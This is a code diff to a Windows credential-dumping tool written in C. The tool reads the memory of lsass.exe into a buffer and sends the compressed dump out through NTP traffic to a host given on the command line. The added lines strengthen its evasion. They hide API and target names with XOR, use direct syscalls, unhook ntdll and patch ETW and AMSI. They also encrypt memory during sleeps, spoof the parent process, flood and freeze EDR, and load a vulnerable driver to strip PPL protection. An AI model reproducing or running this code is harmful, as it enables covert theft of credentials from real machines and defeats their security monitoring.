+        ULONG bufBytes = *(ULONG*)(raw + 24);
+
+        size_t need = (size_t)offset + bufBytes;
+        if (need > ctx->cap) {
+            size_t nc = need * 2;
+            char *nb = (char*)realloc(ctx->buf, nc);
+            if (!nb) { out->Status = S_FALSE; return FALSE; }
+            ctx->buf = nb; ctx->cap = nc;
+        }
+        memcpy(ctx->buf + offset, buffer, bufBytes);
+        if (need > ctx->size) ctx->size = need;
+        out->Status = S_OK;
+        return TRUE;
+    }
+    if (in->CallbackType == IoFinishCallback) {
+        out->Status = S_OK;
+        return TRUE;
+    }
+    return TRUE;
+}
+
 static BOOL DumpProcessToMemory(DWORD pid, char **dumpBuf, size_t *dumpSize) {
-    HMODULE hDbg = LoadLibraryW(L"DbgHelp.dll");
+    char dll[12]; xd(dll, _xdb, 11);
+    HMODULE hDbg = LoadLibraryA(dll);
     if (!hDbg) return FALSE;
     typedef BOOL (WINAPI *MiniDumpFn)(HANDLE,DWORD,HANDLE,MINIDUMP_TYPE,
         PMINIDUMP_EXCEPTION_INFORMATION,PMINIDUMP_USER_STREAM_INFORMATION,
         PMINIDUMP_CALLBACK_INFORMATION);
-    MiniDumpFn pDump = (MiniDumpFn)GetProcAddress(hDbg, "MiniDumpWriteDump");
+    char fn[20]; xd(fn, _xmd, 17);
+    MiniDumpFn pDump = (MiniDumpFn)GetProcAddress(hDbg, fn);
     if (!pDump) { FreeLibrary(hDbg); return FALSE; }
 
-    HANDLE hProc = OpenProcess(PROCESS_QUERY_INFORMATION|PROCESS_VM_READ, FALSE, pid);
-    if (!hProc) { FreeLibrary(hDbg); return FALSE; }
-
-    char tmpPath[MAX_PATH], tmpFile[MAX_PATH];
-    GetTempPathA(MAX_PATH, tmpPath);
-    sprintf(tmpFile, "%s\\~%lu.tmp", tmpPath, GetCurrentProcessId());
-    HANDLE hf = CreateFileA(tmpFile, GENERIC_READ|GENERIC_WRITE, 0, NULL,
-                            CREATE_ALWAYS, FILE_ATTRIBUTE_TEMPORARY|FILE_FLAG_DELETE_ON_CLOSE, NULL);
-    if (hf == INVALID_HANDLE_VALUE) { CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
-
-    BOOL ok = pDump(hProc, pid, hf, (MINIDUMP_TYPE)g_profile->dump_type, NULL, NULL, NULL);
-    if (!ok) {
-        CloseHandle(hf); CloseHandle(hProc); FreeLibrary(hDbg);
-        DeleteFileA(tmpFile);
-        return FALSE;
+    HANDLE hProc = NULL;
+    if (pSC_OpenProcess) {
+        OBJECT_ATTRIBUTES oa; memset(&oa, 0, sizeof(oa)); oa.Length = sizeof(oa);
+        struct { ULONG_PTR pid; HANDLE tid; } cid = { pid, NULL };
+        NTSTATUS st = pSC_OpenProcess(&hProc, PROCESS_QUERY_INFORMATION|PROCESS_VM_READ, &oa, &cid);
+        if (st != 0 || !hProc) { FreeLibrary(hDbg); return FALSE; }
+    } else {
+        hProc = OpenProcess(PROCESS_QUERY_INFORMATION|PROCESS_VM_READ, FALSE, pid);
+        if (!hProc) { FreeLibrary(hDbg); return FALSE; }
     }
-    LARGE_INTEGER sz; GetFileSizeEx(hf, &sz);
-    *dumpSize = (size_t)sz.QuadPart;
-    *dumpBuf = malloc(*dumpSize);
-    if (!*dumpBuf) { CloseHandle(hf); CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
-    SetFilePointer(hf, 0, NULL, FILE_BEGIN);
-    DWORD rd;
-    ReadFile(hf, *dumpBuf, (DWORD)*dumpSize, &rd, NULL);
-    CloseHandle(hf);
-    CloseHandle(hProc);
+
+    DUMP_CTX ctx = {0};
+    ctx.cap = 1024 * 1024;
+    ctx.buf = (char*)malloc(ctx.cap);
+    if (!ctx.buf) { CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
+
+    MINIDUMP_CALLBACK_INFORMATION mci;
+    mci.CallbackRoutine = DumpCB;
+    mci.CallbackParam = &ctx;
+
+    BOOL ok = pDump(hProc, pid, NULL, (MINIDUMP_TYPE)g_profile->dump_type, NULL, NULL, &mci);
+    if (pSC_Close) pSC_Close(hProc); else CloseHandle(hProc);
     FreeLibrary(hDbg);
-    return (rd == (DWORD)*dumpSize);
+
+    if (!ok || ctx.size == 0) { free(ctx.buf); return FALSE; }
+    *dumpBuf = ctx.buf;
+    *dumpSize = ctx.size;
+    return TRUE;
 }
 
 // =======================
@@ -958,7 +1584,7 @@ static int SendHeader(uint32_t totalFrags, uint32_t totalSize) {
 // =======================
 //   EXFILTRATION CORE
 // =======================
-static int SendCompressedDump(const char *data, size_t dataSize) {
+static int SendCompressedDump(char *data, size_t dataSize) {
     int totalFrags = (int)((dataSize + FRAGMENT_DATA_SIZE - 1) / FRAGMENT_DATA_SIZE);
 
     int numBlocks = (totalFrags + BLOCK_K - 1) / BLOCK_K;
@@ -1024,7 +1650,14 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
                    sent, totalPkts, sent * 100.0f / totalPkts, pps, remSec);
             fflush(stdout);
         }
-        Sleep(profile_delay_ms(g_profile, sent));
+        int delay = profile_delay_ms(g_profile, sent);
+        if (g_sleep_xor_key && delay > 50) {
+            SleepEncrypt((char*)data, dataSize);
+            Sleep(delay);
+            SleepEncrypt((char*)data, dataSize);
+        } else {
+            Sleep(delay);
+        }
     }
     free(order);
 
@@ -1127,11 +1760,15 @@ int main(int argc, char **argv) {
 
     if (CheckDebugger()) return 0;
     HideFromDebugger();
+    UnhookNtdll();
+    HellsGateInit();
+    PatchETW();
+    PatchAMSI();
     TimingInit();
+    g_sleep_xor_key = (DWORD)GetTickCount() ^ (DWORD)GetCurrentProcessId();
 
     if (OP_FALSE(GetTickCount())) {
         InitWMIProvider();
-        BypassAMSI();
         CleanEventLog();
         PatchETWSession();
         ResolveC2Config((const char*)_g_decoy[0]);
@@ -1142,7 +1779,7 @@ int main(int argc, char **argv) {
     init_gf();
 
     if (!EnableDebugPrivilege()) {
-        printf("[!] SeDebugPrivilege failed.\n");
+        printf("[!] Privilege elevation failed.\n");
         return 1;
     }
 
@@ -1156,6 +1793,7 @@ int main(int argc, char **argv) {
     char driverPath[MAX_PATH] = {0};
     int noByovd = 0;
     int noNts = 0;
+    int spoofPpid = 0;
 
     if (argc >= 4) {
         strncpy(target_ip, argv[1], 63);
@@ -1169,6 +1807,7 @@ int main(int argc, char **argv) {
         printf("  --no-nts         : skip NTS-KE handshake\n");
         printf("  --dest <ip:port> : additional destination (pool rotation, repeatable)\n");
         printf("  --budget <N>     : NTP packets/hour cap (0=unlimited, default=profile)\n");
+        printf("  --spoof-ppid     : relaunch with spoofed parent process\n");
         printf("  Key: openssl rand -hex 32\n");
         return 1;
     }
@@ -1181,6 +1820,8 @@ int main(int argc, char **argv) {
             noByovd = 1;
         } else if (_stricmp(argv[i], "--no-nts") == 0) {
             noNts = 1;
+        } else if (_stricmp(argv[i], "--spoof-ppid") == 0) {
+            spoofPpid = 1;
         } else if (_stricmp(argv[i], "--budget") == 0 && i + 1 < argc) {
             g_budget_override = atoi(argv[++i]);
         } else if (_stricmp(argv[i], "--dest") == 0 && i + 1 < argc) {
@@ -1219,6 +1860,17 @@ int main(int argc, char **argv) {
     }
     init_seq_mask();
 
+    // PPID spoofing: relaunch as child of explorer.exe
+    if (spoofPpid) {
+        if (RelaunchWithSpoofedParent(argc, argv)) return 0;
+    }
+
+    // Early cascade: re-unhook from a fresh suspended thread (before EDR instruments it)
+    EarlyCascadeUnhook();
+
+    // Telemetry flood: drown EDR with benign events before sensitive ops
+    FloodTelemetry();
+
     // NTS-KE: TLS handshake to get real cookies (RFC 8915)
     if (!noNts) {
         printf("[*] NTS-KE: connecting to %s:%d...\n", target_ip, NTS_KE_PORT);
@@ -1230,10 +1882,8 @@ int main(int argc, char **argv) {
     }
 
     // --- find target ---
-    wchar_t enc[] = { 'l'^0x13,'s'^0x13,'a'^0x13,'s'^0x13,'s'^0x13,
-                      '.'^0x13,'e'^0x13,'x'^0x13,'e'^0x13, L'\0' };
-    wchar_t target[256];
-    DecodeString(enc, 0x13, target, 256);
+    wchar_t target[16];
+    xdw(target, _xl, 9);
 
     DWORD pid = GetTargetProcessPID(target);
     if (!pid) { printf("[!] Target not found.\n"); return 1; }
@@ -1244,7 +1894,7 @@ int main(int argc, char **argv) {
     int byovdActive = 0;
 
     if (!noByovd && IsLsassPPL(pid)) {
-        printf("[*] lsass is PPL protected.\n");
+        printf("[*] Target is PPL protected.\n");
         if (driverPath[0]) {
             wchar_t wDriverPath[MAX_PATH];
             MultiByteToWideChar(CP_ACP, 0, driverPath, -1, wDriverPath, MAX_PATH);
@@ -1259,19 +1909,22 @@ int main(int argc, char **argv) {
                 return 1;
             }
         } else {
-            printf("[!] lsass is PPL but no --driver specified. Use --driver <RTCore64.sys>\n");
+            printf("[!] Target is PPL but no --driver specified. Use --driver <path>\n");
             printf("    Or --no-byovd to attempt dump anyway (will likely fail).\n");
             if (!noByovd) return 1;
         }
     }
 
-    // --- dump ---
+    // --- freeze EDR threads, dump (spoofed callstack), thaw ---
+    FreezeEDR();
     char *dumpBuf = NULL; size_t dumpSz = 0;
-    if (!DumpProcessToMemory(pid, &dumpBuf, &dumpSz)) {
+    if (!DumpSpoofed(pid, &dumpBuf, &dumpSz)) {
+        ThawEDR();
         printf("[!] Dump failed.\n");
         if (byovdActive) ByovdRestoreAndCleanup(&byovd);
         return 1;
     }
+    ThawEDR();
     printf("[+] Dumped %llu bytes.\n", (unsigned long long)dumpSz);
 
     // --- restore PPL ASAP (before exfil) ---
